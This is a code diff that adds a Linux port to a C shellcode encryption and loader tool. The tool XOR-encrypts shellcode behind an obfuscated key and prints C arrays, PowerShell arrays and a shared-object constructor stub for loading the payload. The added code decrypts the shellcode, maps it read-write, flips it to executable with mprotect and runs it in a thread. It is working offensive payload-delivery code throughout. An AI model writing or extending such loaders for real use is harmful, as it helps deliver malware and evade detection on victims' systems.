@@ -3,9 +3,15 @@
 #include "include/terminal.h"
 #include "include/banners.h"
 #include "include/io.h"
+#include "include/random.h"
 
+#ifdef _WIN32
 #include <io.h>
 #include <fcntl.h>
+#else
+#include <pthread.h>
+#include <sys/mman.h>
+#endif
 
 /* Size of a boolean option flag, including NUL (e.g. "-ps"). */
 #define OPTIONAL_ARGUMENT_SIZE (SIZE_T)4
@@ -25,7 +31,11 @@ typedef struct _OPTIONS_LIST {
     OPT QuietMode;
     OPT TestPayload;
     OPT CArrayOnly;
+#ifdef _WIN32
     OPT PowerShellOnly;
+#else
+    OPT SharedObjectOnly;
+#endif
 } OPTIONS_LIST, * POPTIONS_LIST;
 
 #define OPTIONS_COUNT (sizeof(OPTIONS_LIST) / sizeof(OPT))
@@ -58,6 +68,8 @@ PBYTE DecryptKey(BYTE HintByte, PBYTE EncryptedKey, SIZE_T KeySize) {
     }
     return OriginalKey;
 }
+
+#ifdef _WIN32
 
 /*
     Decrypt key + shellcode and execute locally to validate the payload works.
@@ -104,11 +116,105 @@ BOOL TestPayload(PBYTE EncryptedShellcode, PBYTE EncryptedKey, SIZE_T PayloadSiz
     return TRUE;
 }
 
+#else /* POSIX / Linux */
+
+typedef struct PAYLOAD_CONTEXT {
+    void (*Entry)(void);
+} PAYLOAD_CONTEXT;
+
+static void* PayloadThread(void* Arg) {
+    ((PAYLOAD_CONTEXT*)Arg)->Entry();
+    return NULL;
+}
+
+/*
+    Decrypt key + shellcode and execute locally to validate the payload works.
+    Linux equivalent of the Win32 loader: anonymous mmap RW, copy the decoded
+    payload in, mprotect RX, then call it from a pthread. Never maps RWX.
+    Returns TRUE only if the thread was created and joined.
+*/
+BOOL TestPayload(PBYTE EncryptedShellcode, PBYTE EncryptedKey, SIZE_T PayloadSize, SIZE_T KeySize, BYTE HintByte) {
+    pthread_t Thread;
+    PAYLOAD_CONTEXT Context;
+    PBYTE DecryptedKey = NULL;
+
+    info("Testing payload."); info("Decrypting Key");
+    if (!(DecryptedKey = DecryptKey(HintByte, EncryptedKey, KeySize))) {
+        error("Failed to decrypt key."); return FALSE;
+    }
+    info("Key decrypted sucessfully. Decrypting payload.");
+    Xor(EncryptedShellcode, PayloadSize, DecryptedKey, KeySize);
+    free(DecryptedKey);
+
+    /* W^X: anonymous RW mapping, copy, then flip to RX. The mmap ->
+     * mprotect(PROT_EXEC) transition is the Linux behavioral signal. */
+    void* pExec = mmap(NULL, PayloadSize, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (pExec == MAP_FAILED) { apierror("mmap"); return FALSE; }
+    memcpy(pExec, EncryptedShellcode, PayloadSize);
+
+    if (mprotect(pExec, PayloadSize, PROT_READ | PROT_EXEC) != 0) {
+        apierror("mprotect");
+        munmap(pExec, PayloadSize);
+        return FALSE;
+    }
+
+#if defined(__GNUC__)
+    __builtin___clear_cache((char*)pExec, (char*)pExec + PayloadSize);
+#endif
+
+    info("Decrypted payload. Executing payload in local thread.");
+    Context.Entry = (void (*)(void))pExec;
+    int ThreadError = pthread_create(&Thread, NULL, PayloadThread, &Context);
+    if (ThreadError != 0) {
+        error("pthread_create failed: %s", strerror(ThreadError));
+        munmap(pExec, PayloadSize);
+        return FALSE;
+    }
+    info("Created thread. Waiting for it to finish...");
+    fflush(stdout);                             /* keep output if the payload crashes */
+
+    pthread_join(Thread, NULL);
+    munmap(pExec, PayloadSize);
+    info("Shellcode completed execution in style!");
+    return TRUE;
+}
+
+/* Return a heap-allocated C string literal (quoted, escaped) for Path. */
+static char* MakeQuotedCString(const char* Path) {
+    SIZE_T Cap = strlen(Path) * 4 + 3;
+    char* Out = (char*)malloc(Cap);
+    if (!Out) { return NULL; }
+
+    SIZE_T o = 0;
+    Out[o++] = '"';
+    for (const unsigned char* p = (const unsigned char*)Path; *p; p++) {
+        switch (*p) {
+            case '\\': Out[o++] = '\\'; Out[o++] = '\\'; break;
+            case '"':  Out[o++] = '\\'; Out[o++] = '"';  break;
+            case '\n': Out[o++] = '\\'; Out[o++] = 'n';  break;
+            case '\r': Out[o++] = '\\'; Out[o++] = 'r';  break;
+            case '\t': Out[o++] = '\\'; Out[o++] = 't';  break;
+            default:
+                if (*p < 0x20 || *p == 0x7F) {
+                    o += (SIZE_T)sprintf(Out + o, "\\%03o", *p);
+                } else {
+                    Out[o++] = (char)*p;
+                }
+        }
+    }
+    Out[o++] = '"';
+    Out[o] = '\0';
+    return Out;
+}
+
+#endif
+
 /*
     Parse optional flags (argv[FIRST_OPTION_ARG..]) and set the matching option
     Active. Each argument is matched against a fresh scan of the option list.
 */
-VOID SetOptionalArguments(POPTIONS_LIST pOptionsList, INT argc, CHAR* argv[]) {
+VOID SetOptionalArguments(POPTIONS_LIST pOptionsList, int argc, CHAR* argv[]) {
     for (int i = FIRST_OPTION_ARG; i < argc; i++) {
         if (strlen(argv[i]) >= OPTIONAL_ARGUMENT_SIZE) { continue; }
 
@@ -123,6 +229,7 @@ VOID SetOptionalArguments(POPTIONS_LIST pOptionsList, INT argc, CHAR* argv[]) {
 }
 
 int main(int argc, char* argv[]) {
+#ifdef _WIN32
     SetConsoleOutputCP(CP_UTF8);                 /* render the banner's box-drawing/Ø glyphs */
 
     /* When stdout is redirected (file/pipe), text mode makes the CRT scan every
@@ -132,6 +239,7 @@ int main(int argc, char* argv[]) {
     if (!GetConsoleMode(GetStdHandle(STD_OUTPUT_HANDLE), &ConsoleMode)) {
         _setmode(_fileno(stdout), _O_BINARY);
     }
+#endif
     setvbuf(stdout, NULL, _IOFBF, 1 << 20);      /* one big buffer for multi-MB hex dumps */
     printf("%s", Banner);                        /* never pass fixed text as a format string */
 
@@ -145,17 +253,40 @@ int main(int argc, char* argv[]) {
         .QuietMode       = { "-q",  FALSE },    /* suppress shellcode output        */
         .TestPayload     = { "-t",  FALSE },    /* execute payload locally          */
         .CArrayOnly      = { "-c",  FALSE },    /* emit only the C array            */
+#ifdef _WIN32
         .PowerShellOnly  = { "-ps", FALSE },    /* emit only the PowerShell array   */
+#else
+        .SharedObjectOnly = { "-so", FALSE },   /* emit only the Linux .so stub     */
+#endif
     };
 
     if (argc >= 5) {
         SetOptionalArguments(&OptList, argc, argv);
     }
 
+#ifdef _WIN32
+    for (int i = FIRST_OPTION_ARG; i < argc; i++) {
+        if (strcmp(argv[i], "-so") == 0) {
+            error("-so is Linux-only; use -ps for the PowerShell array.");
+            return -1;
+        }
+    }
     /* Default is both output formats; -c / -ps narrow it to one. */
     BOOL ShowBoth = !OptList.CArrayOnly.Active && !OptList.PowerShellOnly.Active;
     BOOL ShowCArray = ShowBoth || OptList.CArrayOnly.Active;
     BOOL ShowPowerShell = ShowBoth || OptList.PowerShellOnly.Active;
+#else
+    for (int i = FIRST_OPTION_ARG; i < argc; i++) {
+        if (strcmp(argv[i], "-ps") == 0) {
+            error("-ps is Windows-only; use -so for the Linux .so constructor stub.");
+            return -1;
+        }
+    }
+    /* Default is both output formats; -c / -so narrow it to one. */
+    BOOL ShowBoth = !OptList.CArrayOnly.Active && !OptList.SharedObjectOnly.Active;
+    BOOL ShowCArray = ShowBoth || OptList.CArrayOnly.Active;
+    BOOL ShowStub = ShowBoth || OptList.SharedObjectOnly.Active;
+#endif
 
     /* argv[1] is either "gen-NNNN" (generate a key) or the literal key to use. */
     CHAR*  KeyCommand       = argv[1];
@@ -194,18 +325,21 @@ int main(int argc, char* argv[]) {
         OriginalKey = (PBYTE)malloc(KeySize);
         if (!OriginalKey) { error("Failed to allocate %zu bytes for key.", KeySize); return -1; }
 
-        srand((unsigned int)GetTickCount());   /* seed; msvcrt kernel32 has no GetTickCount64 */
-        HintByte = (BYTE)(rand() % 0x100);       /* full 0x00..0xFF range */
+        if (!FillRandomBytes(&HintByte, 1)) {
+            error("Failed to generate a random hint byte.");
+            free(OriginalKey);
+            return -1;
+        }
         CreateEncryptedKey(HintByte, KeySize, &EncryptedKey, &OriginalKey);
-        if (!EncryptedKey) { error("Failed to allocate encrypted key."); goto cleanup; }
-        info("Encrypted %zu byte key. Hint byte is 0x%0.2X", KeySize, HintByte);
+        if (!EncryptedKey) { error("Failed to create encrypted key."); goto cleanup; }
+        info("Encrypted %zu byte key. Hint byte is 0x%02X", KeySize, HintByte);
     } else {
-        info("%s will be used as the encryption key. Key is %zu bytes. Hint byte is 0x%0.2X",
+        info("%s will be used as the encryption key. Key is %zu bytes. Hint byte is 0x%02X",
              KeyCommand, KeyCommandLength, HintByte);
         if (!(EncryptedKey = EncryptKey(KeyCommand, KeyCommandLength, &KeyByte))) {
             error("Failed to encrypt key."); return -1;
         }
-        info("Encrypted key with byte 0x%0.2X.", KeyByte);
+        info("Encrypted key with byte 0x%02X.", KeyByte);
         OriginalKey = (PBYTE)KeyCommand;        /* borrowed: argv, not freed */
         KeySize = KeyCommandLength;
     }
@@ -238,8 +372,23 @@ int main(int argc, char* argv[]) {
     PrintHexArray(EncryptedKey, KeySize, "key");
     if (!OptList.QuietMode.Active) {
         if (ShowCArray) { PrintHexArray(EncryptedShellcode, ShellcodeSize, "shellcode"); }
+#ifdef _WIN32
         if (ShowPowerShell) { PrintShellcodePowerShell(EncryptedShellcode, ShellcodeSize); }
+#endif
     }
+#ifndef _WIN32
+    /* The .so stub is small loader code, not a shellcode dump, so it is still
+     * emitted in quiet mode (e.g. `gen-32 payload.bin out.bin -q -so`). */
+    if (ShowStub) {
+        char* QuotedPath = MakeQuotedCString(lpOutFileName);
+        if (!QuotedPath) {
+            error("Out of memory emitting the Linux .so stub.");
+        } else {
+            printf(LinuxConstructorStub, QuotedPath, (unsigned)HintByte);
+            free(QuotedPath);
+        }
+    }
+#endif
 
     printf("\n");
     printf(KeyDecryptionFunction, KeySize, HintByte);
@@ -254,6 +403,7 @@ int main(int argc, char* argv[]) {
     rc = 0;
 
 cleanup:
+    free(pShellcode);
     free(EncryptedShellcode);
     free(EncryptedKey);
     if (GenKey) { free(OriginalKey); }          /* in the user-key path this is argv */
